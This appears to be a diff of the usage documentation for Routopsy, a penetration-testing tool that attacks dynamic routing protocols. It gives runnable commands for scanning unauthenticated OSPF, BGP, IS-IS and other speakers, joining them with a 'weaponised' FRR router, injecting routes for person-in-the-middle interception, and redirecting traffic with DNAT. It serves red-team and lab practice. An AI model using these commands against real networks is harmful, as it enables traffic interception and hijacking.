@@ -1,128 +1,144 @@
-### DRP 
+# DRP usage
 
-1. [Scan](#Scan)
-2. [Attack](#Attack)
-3. [Inject](#Inject)
-4. [Redirect](#Redirect)
-5. [Local Attacks](#Local)
+Dynamic Routing Protocol attacks cover **OSPFv2, RIPv2, EIGRP, IS-IS and BGP**.
+The workflow is the same for all of them:
 
-### Scan
-The purpose of the scan module is to identify potential vulnerabilities and to build 'config templates' which will be used later in the attack command to configure an instance of a [frrouting](https://frrouting.org/) docker container. Take note that the scan module will not build the container/perform any attacks, this is the vulnerability identification phase.
+1. [Scan](#scan) — find vulnerable speakers and build config templates.
+2. [Attack](#attack) — deploy a weaponised router and establish an adjacency.
+3. [Inject](#inject) — advertise networks to pull traffic toward you.
+4. [Redirect](#redirect) — inject **and** terminate the traffic on your host.
+5. [Local](#local) — manipulate only ingress traffic to your local subnet.
 
-To perform a scan, set your `--interface`, specify the `--scan` flag and specify the `--count` which is the amount of packets you want to scan with. 
+All commands run as root from `routopsy-toolkit/`. Remember `--clean` when done.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_scan.png)
+## Scan
 
-A scan can be performed with/without the `--protocol` flag, when not set, all protocols are considered. If you would like to identify specific protocol/s you may specify one or many protocols.
+The scan phase identifies vulnerable configurations and builds FRR config
+templates (in `/tmp/config`, or `--path`) for use in the attack phase. It does
+**not** build containers or attack.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_scan_3.png)
+```bash
+# scan every protocol on eth0
+sudo .venv/bin/python main.py --interface eth0 --scan
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_scan_2.png)
+# scan only OSPF and IS-IS
+sudo .venv/bin/python main.py --interface eth0 --protocol ospf isis --scan
+```
 
-As mentioned above the scan flag will build config templates and save them to `/tmp/config`, should the `--path` flag be negated. Feel free to inspect them :)  
-The example below contains the necessary configuration required to join an identified OSPF process.
+`--count` sets how many packets to capture. For the multicast IGPs (OSPF/RIP/
+EIGRP/IS-IS) a small count works because they chatter continuously. **BGP is
+different** — a BGP OPEN only crosses the wire when a session (re)establishes,
+so use `--scan-timeout` instead of a fixed count:
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_config_template_example_1.png)
+```bash
+# bounded 20s capture — the right way to scan quiet unicast BGP
+sudo .venv/bin/python main.py --interface eth0 --protocol bgp --scan --scan-timeout 20
+```
 
-### Attack
-**NB!** Remember to use the `--clean` flag when you are done with `--attack` commands.
+Example detections:
 
-The attack module will imply `--scan`, but will go one step further and mount the config templates into a [frrouting](https://frrouting.org/) docker container. The result of this is that routopsy is able to establish a neighbour adjacency with an identified protocol and subsequently learns routing information which is automatically shared with the attackers host. This is achieved using docker host networking.
+```
+[+]Detected a vulnerable OSPF configuration for 10.10.10.1
+[+]Detected a vulnerable RIP configuration for 10.40.40.1
+[+]Detected a vulnerable EIGRP configuration for 10.50.50.1
+[+]Detected a vulnerable IS-IS configuration for 10.60.60.1 (system-id 1921.6800.0001, L2, area 49.0001)
+[+]Detected an unauthenticated BGP speaker 10.20.20.1 (AS 65000, router-id 10.20.20.1)
+```
 
-To perform an attack, set your `--interface`, specify the `--attack`, `--target` and `--count` flags. Notice that the `--target` flag has now been included. This is the routing device you have identified to be vulnerable. 
+A generated template (e.g. `/tmp/config/10.10.10.1_ospfd.conf`) contains exactly
+what's needed to join the identified process — inspect or tweak it before
+attacking.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_1.png)
+## Attack
 
-A config template will be built and added to the routopsy-frr docker container. This can be confirmed by accessing the router shell using the `docker exec -it routopsy-frr vtysh` command. Any manual routing configuration can also be configured from this interface.
+`--attack` implies `--scan`, then mounts the templates into an
+[FRRouting](https://frrouting.org/) container (`routopsy-frr`) running on the
+Docker **host network**, so routes it learns are installed into the host's own
+routing table.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_2.png)
+```bash
+sudo .venv/bin/python main.py --interface eth0 --protocol ospf --attack --target 10.10.10.1
+```
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_3.png)
+Inspect the weaponised router at any time:
 
-To verify that routing information has been learnt, the `show ip route` command can be specified within the router shell. It is also possible to filter the routing table for protocol specific routes by modifying the command slightly to `show ip route {protocol}`
+```bash
+sudo docker exec -it routopsy-frr vtysh -c "show ip route"
+```
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_4.png)
+Learned routes also appear on the attacker host (`ip route`), because the
+container uses host networking. From here you can enumerate and pivot into the
+newly-learned networks. Run `--clean` when finished.
 
-It is also possible to verify this by specifying the `route -n` command on the attacker machine. The routopsy-frr docker container is built using the docker host network, which results in DRP learnt routes installed into the host OS routing table.
+## Inject
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_5.png)
+`--inject` implies `--attack`. It advertises a network into the routing domain
+by creating a static (blackhole) route, redistributing it into the protocol, and
+using policy-based routing to forward matched traffic toward the host's default
+gateway — a person-in-the-middle for that prefix.
 
-At this point, you've learnt about some new hosts/networks and you can enumerate and attack from your host/attacker OS.
+```bash
+# OSPF
+sudo .venv/bin/python main.py --interface eth0 --protocol ospf --inject 10.99.0.0/16 --target 10.10.10.1
+# BGP (pair with --scan-timeout so detection fires)
+sudo .venv/bin/python main.py --interface eth0 --protocol bgp --inject 203.0.113.0/24 --target 10.20.20.1 --scan-timeout 20
+# IS-IS
+sudo .venv/bin/python main.py --interface eth0 --protocol isis --inject 10.88.88.0/24 --target 10.60.60.1
+```
 
-**NB!** Remember to use the `--clean` flag when you are done with `--attack` commands.
+Confirm on the victim that the prefix was installed via the attacker, e.g.:
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_6.png)
+```
+O>* 10.99.0.0/16 [110/0] via 10.10.10.254, eth1      # OSPF
+I>* 10.88.88.0/24 [115/10] via 10.60.60.254, eth1    # IS-IS
+*>i 203.0.113.0/24  10.20.20.254                     # BGP
+```
 
-### Inject
+### Protocol notes
 
-**NB!** Remember to use the `--clean` flag when you are done with `--inject` commands.
+- **BGP** peers must accept you. Routopsy defaults the weaponised router's ASN to
+  the victim's observed ASN (the internal-BGP case: a compromised iBGP peer or
+  route-reflector client), and sets `next-hop-self` so the injected prefix
+  advertises correctly. For an eBGP target, edit `router bgp` in the generated
+  `<target>_bgpd.conf` to the ASN the victim expects. The victim must be willing
+  to peer with you (an explicit neighbour, or a permissive `bgp listen range`).
+- **IS-IS** rides 802.3/LLC and has no IP header; Routopsy fingerprints speakers
+  from their L1/L2 LAN hellos and reads the target IP from the Interface-Address
+  TLV. IS-IS SPF convergence after an adjacency can take ~30s before the injected
+  route appears on the victim.
 
-The inject sub-command will imply `--attack`, which will subsequently imply `--scan` as well. As with attack, configuration templates will be mounted into a [frrouting](https://frrouting.org/) docker container. The `--inject` flag will also advertise networks into the relevant DRP. This is accomplished by creating a static route, redistributing that route into the relevant DRP, and finally allowing policy-based routing to route traffic towards the host OS's default gateway.
+## Redirect
 
-To perform an inject attack, set your `--interface`, `--target`, `--count`, `--protocol` and `--inject` flag, where the inject flag will be the host/network you want to perform a Person-in-the-Middle attack against.
+`--redirect` is `--inject` plus an `iptables` DNAT rule, so the matched traffic
+terminates on your host instead of being forwarded to the real gateway — useful
+for honeypots or for forwarding elsewhere with `socat`.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_7.png)
+```bash
+sudo .venv/bin/python main.py --interface eth0 --protocol ospf --redirect 1.3.3.0/24 --target 10.10.10.1
+```
 
-The configuration template applied to the routopsy-frr docker container is shown below. You may have different requirements, and could then fall back to the `--attack` flag and configure the virtual router as you wish.
+## Local
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_8.png)
+`--inject-local` / `--redirect-local` manipulate how traffic *enters* the
+attacker's local subnet, without touching flows that originate there. Useful when
+classic PitM (e.g. ARP spoofing) is mitigated but you can still steer a victim's
+return/ingress traffic.
 
-At this point you should be able to observe all traffic destined to 169.90.0.0/16.
+Two containers are built: an **inner** one that advertises the attacked network
+into the protocol, and an **outer** one that forwards it into the wider network
+but uses a route-map to avoid installing the route itself — so return traffic
+reaches the outer container and is forwarded on to the legitimate host.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_9.png)
+```bash
+sudo .venv/bin/python main.py --interface eth0 --protocol ospf --inject-local 192.168.76.212/32 --target 10.10.10.1
+```
 
-**NB!** Remember to use the `--clean` flag when you are done with `--inject` commands.
+As with redirect, the `-local` redirect variant adds a DNAT rule.
 
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_10.png)
+---
 
-### Redirect
+Practise all of this safely in the [Playground](Playground). When finished:
 
-**NB!** Remember to use the `--clean` flag when you are done with `--redirect` commands.
-
-The only difference between the inject and redirect command is that an iptables DNAT rule is added. The rule prevents traffic to be routed towards the default gateway and terminates the connection on the attacker/host OS. This could be useful in a honeypot scenario, or perhaps when you would want to forward the traffic elsewhere using something like socat.
-
-To perform a redirect attack, set your `--interface`, `--target`, `--count`, `--protocol` and `--redirect` flag, where the redirect flag will be the host/network you want to perform a Person-in-the-Middle attack against.
-
-In the example below, a redirect attack is performed against the 1.3.3.0/24 network. A socat listener is configured on the attacker host which forwards traffic onto a SSH honeypot.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_11.png)
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_12.png)
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_13.png)
-
-**NB!** Remember to use the `--clean` flag when you are done with `--redirect` commands.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_14.png)
-
-### Local
-
-**NB!** Remember to use the `--clean` flag when you are done with `--inject-local` or `--redirect-local` attacks.
-
-The local variant of the inject and redirect flags manipulate how traffic enters the attackers local subnet. These attacks do not manipulate traffic flows originating from the attackers local subnet. This could be useful where typical PitM techniques have been mitigated. For example, you may not be able to ARP spoof a victim, but with this attack you would be able to redirect the victims return/ingress traffic destined to the local subnet. 
-
-To perform a local attack, set your `--interface`, `--target`, `--count`, `--protocol` and `--inject-local` or `--redirect-local` flag followed by the host on your local subnet which you are attacking.
-
-The example below demonstrates interception of traffic sourced from 10.0.6.0/24 destined to a host on the same network as the attacker (192.168.76.212). For the local attacks, two docker containers are built, an inner and an outer container. The purpose of the inner container is to advertise a network (The one we are attacking) into the OSPF process. The outer container will forward this into the larger network but will NOT install this newly advertised network/route into it's own routing table. The result of this is that return traffic is sent to the outer container and then forwarded onto the legitimate host. Negating the routing update from the inner container allows us to forward the traffic onto the legitimate host, instead of the inner container.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_15.png)
-
-Below the inner container can be seen redistributing a static route into the OSPF process.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_18.png)
-
-Below the outer container makes use of route-maps to prevent the routing entry from being installed into its routing table.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_19.png)
-
-For demonstration purposes, an SMB session is established to the SMB server on the same local network.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_16.png)
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_17.png)
-
-The only difference the `--redirect-local` flag would introduce, would again be a DNAT iptables rule, as mentioned above in the [Redirect](#Redirect) section.
-
-**NB!** Remember to use the `--clean` flag when you are done with `--inject-local` or `--redirect-local` attacks.
-
-![](https://github.com/sensepost/routopsy/raw/master/docs/images/drp_attack_20.png)
+```bash
+sudo .venv/bin/python main.py --interface eth0 --clean
+```
